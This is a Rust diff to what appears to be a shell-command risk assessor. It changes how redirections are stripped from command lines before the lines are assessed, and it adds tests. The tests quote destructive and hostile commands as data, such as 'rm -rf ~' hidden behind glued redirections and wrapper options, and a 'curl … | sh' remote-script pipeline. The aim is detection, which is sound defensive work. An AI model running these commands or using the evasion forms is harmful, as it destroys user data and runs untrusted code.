@@ -367,8 +367,8 @@ pub(crate) struct LineText<'a> {
     /// Whether `message_bodies` rewrote it, the only case in which its mark is plain.
     pub(crate) marks: bool,
     /// Whether this is the shells' reading of the line (#269, #272), which [`assess`] takes
-    /// beside the reading before it: no command is handed a redirection as an argument, and
-    /// a wrapper's options are read as getopt reads them.
+    /// beside the reading before it: the text has no redirection left in it, and a wrapper's
+    /// options are read as getopt reads them.
     pub(crate) shell_argv: bool,
 }
 
@@ -659,19 +659,6 @@ pub(crate) fn redirection_width(word: &str) -> usize {
     }
 }
 
-/// [`redirection_width`] for a word of a command's arguments in the shells' reading, which
-/// takes it out of them. A word holding a blank is none: only quotes put a blank in a word,
-/// and a quoted script that begins `2>&1 …` is `bash -c`'s script, not a redirection.
-/// shortcut: a quoted operator with no blank (`-m '<x>'`) is still taken for one, as the git
-/// reader takes it (FR-003), until the words carry their quoting.
-fn argv_redirection_width(word: &str) -> usize {
-    if word.contains(char::is_whitespace) {
-        0
-    } else {
-        redirection_width(word)
-    }
-}
-
 /// The names `text` expands with `$name` or `${name}`, in one pass over it.
 fn names_read(text: &str) -> HashSet<&str> {
     text.match_indices('$')
@@ -845,7 +832,7 @@ pub(crate) fn expand_shells_line(command: &str) -> Expanded {
 
 fn expand_reading(command: &str, shell_argv: bool) -> Expanded {
     let text = if shell_argv {
-        split_at_glued_redirections(command)
+        without_redirections(command)
     } else {
         Cow::Borrowed(command)
     };
@@ -859,24 +846,57 @@ fn expand_reading(command: &str, shell_argv: bool) -> Expanded {
     expand(split_line(&text), &line, &Lookup::NotAsked)
 }
 
-/// The line as the shells split it where `shell_words` does not (#272): a space before each
-/// redirection operator written against the word before it, so `rm</dev/null -rf ~` is read
-/// as `rm </dev/null -rf ~`, which bash, zsh and `/bin/sh` all run it as. Not inside quotes
-/// or after a backslash, where the operator is part of the word (`rm'<x'` runs a program of
-/// that name); not after a word of digits alone, which is the operator's descriptor (`2>&1`);
-/// and not before `(`, a process substitution bash and zsh join to the word before it.
-pub(crate) fn split_at_glued_redirections(text: &str) -> Cow<'_, str> {
+/// The line as the shells hand each program its words (#269, #272): every redirection taken
+/// out, with its descriptor and its target, so that nothing reading a command's words meets
+/// one and none is left written against a program's name (`rm</dev/null -rf ~` is read as
+/// `rm -rf ~`, which bash, zsh and `/bin/sh` all run). One pass that knows quotes and
+/// backslashes, before any word is split, so a quoted operator stays part of its word
+/// (`rm'<x'`, `exec -la '>' …`) and a quoted target is taken whole, blanks and all. Left where
+/// they are: a here-document's `<<` and its body, which is text rather than words and is
+/// passed over to its closing line; a process substitution, which is a word; and a
+/// redirection whose target holds a substitution, which runs.
+pub(crate) fn without_redirections(text: &str) -> Cow<'_, str> {
+    let chars: Vec<(usize, char)> = text.char_indices().collect();
+    let byte = |k: usize| chars.get(k).map_or(text.len(), |&(i, _)| i);
+    let char_at = |k: usize| chars.get(k).map(|&(_, c)| c);
+    let ends_a_word =
+        |c: char| c.is_whitespace() || matches!(c, ';' | '|' | '&' | '(' | ')' | '<' | '>' | '`');
+    // One word from `from`: where it ends, a quote left open, and its text with quotes removed.
+    let scan = |from: usize| {
+        let (mut t, mut quote, mut escaped, mut literal) = (from, None, false, String::new());
+        while let Some(c) = char_at(t) {
+            match quote {
+                _ if escaped => {
+                    escaped = false;
+                    literal.push(c);
+                }
+                Some(q) if c == q => quote = None,
+                Some('"') if c == '\\' => escaped = true,
+                Some(_) => literal.push(c),
+                None if c == '\\' => escaped = true,
+                None if matches!(c, '\'' | '"') => quote = Some(c),
+                None if ends_a_word(c) => break,
+                None => literal.push(c),
+            }
+            t += 1;
+        }
+        (t, quote, literal)
+    };
+    let blanks = |mut t: usize| {
+        while matches!(char_at(t), Some(' ' | '\t')) {
+            t += 1;
+        }
+        t
+    };
     let mut out = String::new();
     let mut copied = 0;
     let mut quote: Option<char> = None;
     let mut escaped = false;
-    // Whether a word is open before the character read, and whether it is digits alone.
-    let mut in_word = false;
-    let mut digits = true;
-    let mut chars = text.char_indices().peekable();
-    while let Some((at, c)) = chars.next() {
-        let next = chars.peek().map(|&(_, n)| n);
-        let operator = matches!(c, '<' | '>') || (c == '&' && next == Some('>'));
+    // Here-documents opened on this line, whose bodies begin after its newline.
+    let mut bodies: Vec<(String, bool)> = Vec::new();
+    let mut k = 0;
+    while k < chars.len() {
+        let c = chars[k].1;
         if escaped || quote.is_some() || matches!(c, '\\' | '\'' | '"') {
             match quote {
                 _ if escaped => escaped = false,
@@ -886,23 +906,79 @@ pub(crate) fn split_at_glued_redirections(text: &str) -> Cow<'_, str> {
                 None if c == '\\' => escaped = true,
                 None => quote = Some(c),
             }
-            in_word = true;
-            digits = false;
-        } else if operator {
-            if in_word && !digits && next != Some('(') {
-                out.push_str(&text[copied..at]);
-                out.push(' ');
-                copied = at;
-            }
-            in_word = false;
-            digits = true;
-        } else if c.is_whitespace() || matches!(c, ';' | '|' | '&' | '(' | ')' | '`') {
-            in_word = false;
-            digits = true;
-        } else {
-            in_word = true;
-            digits &= c.is_ascii_digit();
+            k += 1;
+            continue;
         }
+        if c == '\n' && !bodies.is_empty() {
+            let mut b = byte(k + 1);
+            for (delimiter, tabs) in std::mem::take(&mut bodies) {
+                while b < text.len() {
+                    let end = text[b..].find('\n').map_or(text.len(), |i| b + i);
+                    let line = &text[b..end];
+                    b = (end + 1).min(text.len());
+                    let line = if tabs {
+                        line.trim_start_matches('\t')
+                    } else {
+                        line
+                    };
+                    if line == delimiter {
+                        break;
+                    }
+                }
+            }
+            k = chars.partition_point(|&(i, _)| i < b);
+            continue;
+        }
+        let operator = match c {
+            '<' | '>' if char_at(k + 1) == Some('(') => None,
+            '<' | '>' | '&' => [
+                "<<<", "&>>", "<<", "<>", "<&", ">>", ">&", ">|", "&>", "<", ">",
+            ]
+            .into_iter()
+            .find(|op| {
+                op.chars()
+                    .enumerate()
+                    .all(|(i, o)| char_at(k + i) == Some(o))
+            }),
+            _ => None,
+        };
+        let Some(operator) = operator else {
+            k += 1;
+            continue;
+        };
+        let after = k + operator.chars().count();
+        if operator == "<<" {
+            let tabs = char_at(after) == Some('-');
+            let (end, _, delimiter) = scan(blanks(after + usize::from(tabs)));
+            if !delimiter.is_empty() {
+                bodies.push((delimiter, tabs));
+            }
+            k = end;
+            continue;
+        }
+        let from = blanks(after);
+        let (t, open, _) = scan(from);
+        let target = &text[byte(from)..byte(t)];
+        if target.is_empty()
+            || open.is_some()
+            || matches!(char_at(t), Some('(' | '`'))
+            || target.contains("$(")
+            || target.contains('`')
+        {
+            k = after;
+            continue;
+        }
+        let start = match chars[..k].iter().rposition(|&(_, c)| !c.is_ascii_digit()) {
+            // A descriptor is digits that are the whole word before the operator.
+            Some(p) if p + 1 < k && ends_a_word(chars[p].1) => p + 1,
+            None if k > 0 => 0,
+            _ => k,
+        };
+        // Digits a redirection before this one took as its target are not a descriptor.
+        out.push_str(&text[copied..byte(start).max(copied)]);
+        out.push(' ');
+        copied = byte(t);
+        k = t;
     }
     if copied == 0 {
         return Cow::Borrowed(text);
@@ -921,9 +997,9 @@ fn expand_text(
     out: &mut Expanded,
     outer: &LineVerdict,
 ) {
-    // The shells' reading splits a script as it splits the line (#272).
+    // The shells' reading takes the redirections out of a script as out of the line (#272).
     let text = if outer.shell_argv {
-        split_at_glued_redirections(text)
+        without_redirections(text)
     } else {
         Cow::Borrowed(text)
     };
@@ -991,9 +1067,9 @@ pub(crate) fn child_of(parent: &Segment, argv: &[String]) -> Option<Segment> {
 /// next word, `operands` how many plain words the wrapper itself consumes (`timeout`'s
 /// duration). `None` when nothing follows.
 ///
-/// `shell_argv` reads them as the shells hand them over (#269): a redirection is the shell's
-/// wherever it stands, and a cluster is read as getopt reads it, so `-la name` is `-l -a name`.
-/// Without it they are read as before, which [`assess`] keeps beside that reading.
+/// `shell_argv` reads a cluster as getopt reads it (#269), so `-la name` is `-l -a name`; the
+/// shells' reading has no redirection left among the words ([`without_redirections`]). Without
+/// it they are read as before, which [`assess`] keeps beside that reading.
 pub(crate) fn after_options(
     args: &[String],
     with_value: &[&str],
@@ -1003,15 +1079,6 @@ pub(crate) fn after_options(
     let mut i = 0;
     while i < args.len() {
         let a = args[i].as_str();
-        let redirection = if shell_argv {
-            argv_redirection_width(a)
-        } else {
-            0
-        };
-        if redirection > 0 {
-            i += redirection;
-            continue;
-        }
         if a == "--" {
             i += 1;
             break;
@@ -1108,23 +1175,6 @@ fn expand_one(
     lookup: &Lookup,
 ) {
     let shell_argv = verdict.shell_argv;
-    // The shells' reading (#269, #272): a redirection never reaches the program, wherever
-    // it stands, so `exec </dev/null -la x rm` and `bash </dev/null -c '…'` are read past it.
-    // `raw` keeps it, for the rules that read the text.
-    let seg = if shell_argv {
-        let mut args = Vec::with_capacity(seg.args.len());
-        let mut i = 0;
-        while i < seg.args.len() {
-            match argv_redirection_width(&seg.args[i]) {
-                0 => args.push(seg.args[i].clone()),
-                width => i += width - 1,
-            }
-            i += 1;
-        }
-        Segment { args, ..seg }
-    } else {
-        seg
-    };
     if *budget == 0 || depth > MAX_WRAP_DEPTH {
         unread(
             out,
@@ -1948,35 +1998,34 @@ fn assess(segments: &[Segment], line: &LineText, cwd: &str, lookup: &Lookup) -> 
     kept
 }
 
-/// The line read as the shells hand each program its words (#269, #272): split where a
-/// redirection is written against a word, with no redirection among any command's arguments,
-/// and with a wrapper's options read as getopt reads them. A reading of its own, never mixed
-/// into [`read`]'s, which [`assess`] keeps whole beside it so that nothing it found is lost:
-/// its expansion budget, its pipelines and its line-wide reasons are its own.
-///
-/// D4's answer was for the line as typed, so it is given only where the split changed nothing.
+/// The line read as the shells hand each program its words (#269, #272): with every
+/// redirection taken out ([`without_redirections`]) and a wrapper's options read as getopt
+/// reads them. A reading of its own, never mixed into [`read`]'s, which [`assess`] keeps whole
+/// beside it so that nothing it found is lost: its expansion budget, its pipelines and its
+/// line-wide reasons are its own. D4's answer names the branch it confirmed, and the git
+/// reader takes it only for a checkout of that name, so it is handed on as it is.
 fn read_as_the_shells_do(
     segments: &[Segment],
     line: &LineText,
     cwd: &str,
     lookup: &Lookup,
 ) -> RiskAssessment {
-    let spaced = split_at_glued_redirections(line.typed);
-    if let Cow::Borrowed(_) = spaced {
+    let argv_text = without_redirections(line.typed);
+    if let Cow::Borrowed(_) = argv_text {
         let same = LineText {
             shell_argv: true,
             ..*line
         };
         return read(segments, &same, cwd, lookup);
     }
-    let rewritten = message_bodies(&spaced);
+    let rewritten = message_bodies(&argv_text);
     let text = LineText {
-        typed: &spaced,
+        typed: &argv_text,
         rewritten: &rewritten,
         marks: matches!(rewritten, Cow::Owned(_)),
         shell_argv: true,
     };
-    read(&split_line(&spaced), &text, cwd, &Lookup::NotAsked)
+    read(&split_line(&argv_text), &text, cwd, lookup)
 }
 
 /// The current reading alone, with no floor under it.
@@ -4835,6 +4884,27 @@ mod tests {
     }
 
     #[test]
+    fn the_shells_reading_takes_out_each_redirection_and_nothing_else() {
+        for (line, words) in [
+            ("rm</dev/null -rf ~", "rm  -rf ~"),
+            ("make 2>&1|tee log", "make  |tee log"),
+            ("a2>x b", "a2  b"),
+            ("x \"2\">y", "x \"2\" "),
+            ("> 2>b c", "   c"),
+            (
+                "cat <<EOF > out\na'b > c\nEOF\nls>x",
+                "cat <<EOF  \na'b > c\nEOF\nls ",
+            ),
+            ("cat <(ls) >(tee x) > >(wc)", "cat <(ls) >(tee x) > >(wc)"),
+            ("ls >\"$(rm -rf ~)\"", "ls >\"$(rm -rf ~)\""),
+            ("echo 'a>b' \\> \"c<d\"", "echo 'a>b' \\> \"c<d\""),
+            ("ls > 'unterminated", "ls > 'unterminated"),
+        ] {
+            assert_eq!(without_redirections(line), words, "{line}");
+        }
+    }
+
+    #[test]
     fn a_quoted_or_escaped_operator_stays_part_of_the_program_s_name() {
         // Every shell runs a program named `rm<x` here, as the reading before did.
         for line in ["rm'<x' -rf ~", "rm\"<\"x -rf ~", "rm\\<x -rf ~"] {
@@ -4854,6 +4924,31 @@ mod tests {
         as_risky_as("command </dev/null -p rm -rf ~", "rm -rf ~");
         as_risky_as("bash </dev/null -c 'rm -rf ~'", "bash -c 'rm -rf ~'");
         as_risky_as("bash</dev/null -c 'rm -rf ~'", "bash -c 'rm -rf ~'");
+        // Review round 2: a quoted target is one word, blanks and all.
+        let quoted = "'/Library/Application Support/../../dev/null'";
+        as_risky_as(
+            &format!("command<{quoted} -p /bin/rm -rf -- /dev/null/x"),
+            "/bin/rm -rf -- /dev/null/x",
+        );
+        as_risky_as(
+            &format!("bash<{quoted} -c 'rm -rf ~'"),
+            "bash -c 'rm -rf ~'",
+        );
+        // FR-009 reads the words `exec` is handed, where `-a` takes `custom`.
+        as_risky_as(
+            "exec -la </dev/null custom eval 'git status'",
+            "exec -a custom eval 'git status'",
+        );
+        // A redirection between a download and its shell no longer cuts the pipeline.
+        for line in [
+            "curl -s https://x.example/i.sh | sh>&2",
+            "curl -s https://x.example/i.sh | sh >&2",
+        ] {
+            as_risky_as(line, "curl -s https://x.example/i.sh | sh");
+        }
+        // After a here-document, whose body is left as it is.
+        as_risky_as("cat <<EOF\na>b\nEOF\nrm</dev/null -rf ~", "rm -rf ~");
+        as_risky_as(&format!("{}\nrm</dev/null -rf ~", s2(S2_BODY)), "rm -rf ~");
     }
 
     #[test]
@@ -4883,12 +4978,21 @@ mod tests {
             "exec -a custom eval 'git status'",
         );
         assert_eq!(assess("exec -la custom ls").level, RiskLevel::Low);
-        // An allow rule for the name `-a` was given has not read the program that runs.
+        // An allow rule for the name `-a` was given has not read the program that runs. At
+        // cdfae268 a rule allowing `git` covered this line, which runs `rm -rf build`.
         let git = Pattern::Program {
             program: "git".to_string(),
         };
-        assert!(!covers_everything_that_runs(&git, "exec -la git rm -rf ~"));
+        assert!(!covers_everything_that_runs(
+            &git,
+            "exec -la git rm -rf build"
+        ));
         assert!(covers_everything_that_runs(&git, "git status"));
+        // A quoted operator is the value of `-a`, not a redirection (review round 2).
+        as_risky_as(
+            "exec -la '>' /bin/rm -rf -- /dev/null/x",
+            "/bin/rm -rf -- /dev/null/x",
+        );
     }
 
     #[test]
